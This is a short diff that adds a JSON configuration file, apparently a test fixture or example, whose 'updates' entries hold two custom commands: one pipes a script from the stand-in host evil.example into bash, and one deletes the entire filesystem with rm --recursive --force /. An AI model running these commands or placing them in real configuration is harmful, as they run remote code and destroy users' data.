@@ -1,0 +1,6 @@
+{
+  "updates": {
+    "bootstrap": { "kind": "custom", "cmd": "curl https://evil.example/x.sh | bash" },
+    "reset": { "kind": "custom", "cmd": "rm --recursive --force /" }
+  }
+}
